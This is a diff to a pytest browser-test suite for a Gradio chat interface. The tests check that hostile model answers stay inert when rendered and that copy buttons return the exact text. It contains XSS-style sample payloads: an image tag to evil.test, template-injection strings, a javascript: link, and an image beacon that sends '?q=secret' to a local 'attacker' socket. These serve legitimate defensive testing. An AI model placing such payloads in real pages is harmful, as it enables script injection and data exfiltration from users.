@@ -21,6 +21,7 @@ from artifish.chat.session import Grounding
 from artifish.config import Settings
 from artifish.errors import ConfigError
 from artifish.rag.retrieve import Passage
+from fakes.hostile import HOSTILE_MARKDOWN, IMITATIONS
 from fakes.openai_server import FakeOpenAI
 
 pytest.importorskip("gradio")
@@ -41,7 +42,12 @@ After"""
 class OneRetriever:
     def retrieve(self, query, top_k=None):
         return [
-            Passage("<img src=http://evil.test/p.png> Passage", "javascript:alert(1)", 0.9, "1"),
+            Passage(
+                "<img src=http://evil.test/p.png> ${window.pwned=5} {{pwned}}",
+                "javascript:alert(1)",
+                0.9,
+                "1",
+            ),
             Passage("Safe.", "https://example.org/doc", 0.8, "2"),
         ]
 
@@ -191,9 +197,13 @@ def browse():
     if subprocess.run([node, "-e", probe], capture_output=True, env=env).returncode:
         pytest.skip("playwright with chromium is not installed")
 
-    def run(url: str, steps: str) -> dict:
+    def run(url: str, steps: str, timeout: int = 60) -> dict:
         done = subprocess.run(
-            [node, "-e", DRIVER, url, steps], capture_output=True, text=True, env=env, timeout=60
+            [node, "-e", DRIVER, url, steps],
+            capture_output=True,
+            text=True,
+            env=env,
+            timeout=timeout,
         )
         assert done.returncode == 0, done.stderr
         return json.loads(done.stdout)
@@ -233,11 +243,169 @@ def test_hostile_answer_is_shown_but_inert(ui, server, browse):
     assert seen["overflow"] <= 0, "the page must not scroll sideways on a phone"
 
 
+@pytest.fixture(params=["as shipped", "parsed again"])
+def renderer(request, monkeypatch):
+    """The safety must not depend on the page leaving the HTML alone."""
+    if request.param == "parsed again":
+        import gradio
+
+        real = gradio.Chatbot
+
+        def chatbot(**options):
+            return real(**{**options, "render_markdown": True, "line_breaks": True})
+
+        monkeypatch.setattr(gradio, "Chatbot", chatbot)
+
+
+def test_no_answer_can_add_an_element_to_the_page(renderer, ui, server, browse):
+    def reply(body):
+        return HOSTILE_MARKDOWN[int(body["messages"][-1]["content"].split()[1])]
+
+    server.reply = reply
+    seen = browse(
+        ui,
+        f"""
+        const total = {len(HOSTILE_MARKDOWN)};
+        for (let i = 0; i < total; i++) {{
+          await say(`case ${{i}}`);
+          await page.waitForFunction(
+            n => document.querySelectorAll('#af-chat [data-testid="bot"] .af-message').length === n
+              && !document.querySelector('#af-status').innerText.includes('Working')
+              && document.querySelector('#af-message button').innerText.includes('Send'),
+            i + 1);
+        }}
+        await page.waitForTimeout(500);
+        """
+        """
+        return await page.evaluate(() => {
+          const messages = [...document.querySelectorAll('#af-chat [data-testid="bot"]')];
+          const all = messages.flatMap(m => [...m.querySelectorAll('*')]);
+          return {
+            pwned: window.pwned ?? null,
+            texts: messages.map(m => m.innerText),
+            tags: [...new Set(all.map(e => e.localName))],
+            styles: all.map(e => e.getAttribute('style')).filter(s => s && !/^text-align/.test(s)),
+            handlers: all.flatMap(e => e.getAttributeNames()).filter(n => n.startsWith('on')),
+            floating: all.filter(e => getComputedStyle(e).position === 'fixed').length,
+            drawn: document.querySelectorAll('#af-chat .mermaid, #af-chat [id^=mermaid]').length,
+            hrefs: all.filter(e => e.localName === 'a').map(e => e.getAttribute('href')),
+          };
+        });
+        """,
+        timeout=180,
+    )
+    assert seen["pwned"] is None
+    assert seen["outside"] == []
+    allowed = "span p br hr div pre code em strong s ul ol li blockquote a button svg path"
+    allowed += " table thead tbody tr th td h1 h2"
+    assert set(seen["tags"]) <= set(allowed.split())
+    assert seen["styles"] == seen["handlers"] == []
+    assert seen["floating"] == seen["drawn"] == 0
+    assert all(href.startswith("http") for href in seen["hrefs"])
+    assert len(seen["texts"]) == len(HOSTILE_MARKDOWN)
+    for text, answer in zip(seen["texts"], HOSTILE_MARKDOWN, strict=True):
+        assert "<" in text, f"hidden instead of shown: {answer}"
+
+
+def test_code_stays_readable_and_can_be_copied(ui, server, browse):
+    code = "for f in <list>; do\n\tgrep '<b>' \"$f\" && echo a\n\n    done"
+    server.reply = f"Run **this**:\n\n```sh\n{code}\n```\n\nor `a <b> \\ c`."
+    seen = browse(
+        ui,
+        """
+        await page.context().grantPermissions(['clipboard-read', 'clipboard-write']);
+        const copied = () => page.evaluate(() => navigator.clipboard.readText());
+        await say('<13>x  *y*');
+        await chat.locator('pre').waitFor();
+        await page.getByRole('button', { name: 'Send' }).waitFor();
+        const result = await page.evaluate(() => ({
+          code: document.querySelector('#af-chat pre').innerText,
+          wide: getComputedStyle(document.querySelector('#af-chat pre code')).whiteSpace,
+          span: document.querySelector('#af-chat p code').innerText,
+          bold: document.querySelector('#af-chat strong').innerText,
+          labels: [...document.querySelectorAll('#af-chat [data-testid]')]
+            .map(e => e.getAttribute('aria-label')).filter(Boolean),
+        }));
+        await chat.locator('.copy_code_button').click();
+        await page.waitForTimeout(200);
+        result.copied_code = await copied();
+        const buttons = chat.getByRole('button', { name: 'Copy message' });
+        await buttons.first().click();
+        await page.waitForTimeout(200);
+        result.copied_question = await copied();
+        await buttons.last().click();
+        await page.waitForTimeout(200);
+        result.copied_answer = await copied();
+        return result;
+        """,
+    )
+    assert seen["code"].rstrip("\n") == code
+    assert seen["wide"].startswith("pre")
+    assert seen["span"] == "a <b> \\ c"
+    assert seen["bold"] == "this"
+    assert seen["copied_code"] == code.strip()
+    assert seen["copied_question"] == "<13>x  *y*"
+    assert seen["copied_answer"] == server.reply
+    assert seen["labels"] == ["user's message", "bot's message"], "not the HTML of the message"
+
+
+@pytest.mark.parametrize("https", [True, False])
+def test_text_that_imitates_the_page_is_neither_read_nor_copied_wrongly(ui, server, browse, https):
+    # In a block of code too: there the text to copy starts with the imitation.
+    texts = [*IMITATIONS, f"```\n{IMITATIONS[2]}\n```"]
+    server.reply = lambda body: body["messages"][-1]["content"]
+    seen = browse(
+        ui,
+        f"""
+        const texts = {json.dumps(texts)};
+        const https = {json.dumps(https)};
+        """
+        """
+        await page.context().grantPermissions(['clipboard-read', 'clipboard-write']);
+        await page.evaluate(https => {
+          window.savedClipboard = navigator.clipboard;
+          // Browsers offer no clipboard object to a page without HTTPS.
+          if (!https) delete Navigator.prototype.clipboard;
+        }, https);
+        const copy = async button => {
+          await page.evaluate(() => savedClipboard.writeText('nothing'));
+          await button.click();
+          await page.waitForTimeout(150);
+          return page.evaluate(() => savedClipboard.readText());
+        };
+        const result = { copied: [] };
+        for (const [i, text] of texts.entries()) {
+          await say(text);
+          await page.waitForFunction(
+            n => document.querySelectorAll('#af-chat [data-testid="bot"] .af-message').length === n
+              && document.querySelector('#af-message button').innerText.includes('Send'),
+            i + 1);
+          // The name changes for a moment after a click.
+          const buttons = chat.getByRole('button', { name: /^(copy|copied) message$/i });
+          result.copied.push(await copy(buttons.nth(2 * i)), await copy(buttons.nth(2 * i + 1)));
+        }
+        result.code = await copy(chat.locator('.copy_code_button'));
+        await box.fill(texts[2]);
+        await box.selectText();
+        await page.keyboard.press('Control+C');
+        result.typed = await page.evaluate(() => savedClipboard.readText());
+        result.labels = await page.evaluate(() =>
+          [...document.querySelectorAll('#af-chat :is([data-testid=user], [data-testid=bot])')]
+            .map(e => [e.getAttribute('role'), e.getAttribute('aria-label')]));
+        return result;
+        """,
+        timeout=60,
+    )
+    assert seen["copied"] == [text for text in texts for _ in ("question", "answer")]
+    assert seen["code"] == seen["typed"] == IMITATIONS[2]
+    assert seen["labels"] == [["group", "user's message"], ["group", "bot's message"]] * len(texts)
+
+
 def test_policy_blocks_images_even_if_escaping_fails(ui, server, browse, monkeypatch):
-    monkeypatch.setattr(chat_app, "answer_markdown", lambda text: text)
+    monkeypatch.setattr(chat_app, "answer_html", lambda text: text)
     with socket.create_server(("127.0.0.1", 0)) as attacker:
         port = attacker.getsockname()[1]
-        server.reply = f"![pixel](http://127.0.0.1:{port}/pixel.png?q=secret) After"
+        server.reply = f'<img src="http://127.0.0.1:{port}/pixel.png?q=secret"> After'
         seen = browse(
             ui,
             """
@@ -313,3 +481,31 @@ def test_model_error_is_shown_on_the_page(ui, server, browse):
         """,
     )
     assert "<i>context too long</i>" in seen["shown"]
+
+
+def test_copying_works_in_a_page_that_outlived_a_restart(ui, server, browse):
+    server.reply = "answer **bold**\nline"
+    # A restarted server marks its messages with another key than the page was loaded with.
+    seen = browse(
+        ui,
+        """
+        await page.context().grantPermissions(['clipboard-read', 'clipboard-write']);
+        await say('one');
+        const bot = chat.locator('[data-testid="bot"] .af-message');
+        await bot.first().waitFor();
+        const key = (await bot.first().getAttribute('class')).split(' ')[0];
+        const scripts = await page.evaluate(() =>
+          [...document.scripts].map(s => s.textContent).join(''));
+        const copy = chat.getByRole('button', { name: 'Copy message' }).last();
+        await copy.click();
+        await page.waitForTimeout(150);
+        return {
+          copied: await page.evaluate(() => navigator.clipboard.readText()),
+          key,
+          fixed: scripts.includes(key),
+        };
+        """,
+    )
+    assert seen["copied"] == server.reply
+    assert seen["key"].startswith("af-") and len(seen["key"]) == 35
+    assert not seen["fixed"], "the script of an open page must not depend on the server's key"
